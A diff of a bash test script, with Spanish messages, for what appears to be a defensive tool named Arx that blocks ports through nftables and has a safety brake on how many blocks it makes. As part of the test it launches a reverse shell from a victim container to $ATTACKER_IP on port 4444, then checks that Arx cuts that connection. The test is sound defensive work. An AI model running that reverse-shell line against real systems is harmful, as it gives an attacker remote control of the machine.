@@ -28,7 +28,8 @@ v bash -c 'for p in 7001 7002 7003 7004 7005 7006 7007 7008; do systemd-run --qu
 tripped() { docker exec "$VIC" arx status | grep -q "SAFETY BRAKE"; }
 if wait_for 70 tripped; then pass "el freno salta y Arx deja de actuar"; else fail "el freno salta y Arx deja de actuar"; fi
 BLOCKED=$(v nft list set inet arx block_tcp | grep -oE '700[0-9]' | sort -u | wc -l)
-if [ "$BLOCKED" -le 5 ]; then pass "se detuvo en el límite ($BLOCKED puertos de 8)"; else fail "se detuvo en el límite ($BLOCKED puertos de 8)"; fi
+# testigo: alguno se bloqueó (el freno salta después de actuar): si nft no contestara, saldría 0
+if [ "$BLOCKED" -ge 1 ] && [ "$BLOCKED" -le 5 ]; then pass "se detuvo en el límite ($BLOCKED puertos de 8)"; else fail "se detuvo en el límite ($BLOCKED puertos de 8)"; fi
 docker exec -d "$VIC" bash -c "bash -i >& /dev/tcp/$ATTACKER_IP/4444 0>&1"
 c2_cut() { local out; out=$(docker exec "$VIC" nft list set inet arx c2_out4 2>/dev/null); grep -q "$ATTACKER_IP" <<<"$out"; }
 if wait_for 70 c2_cut; then pass "agotado el freno, el reverse shell sí se corta (cupo para críticos)"; else fail "agotado el freno, el reverse shell sí se corta"; fi
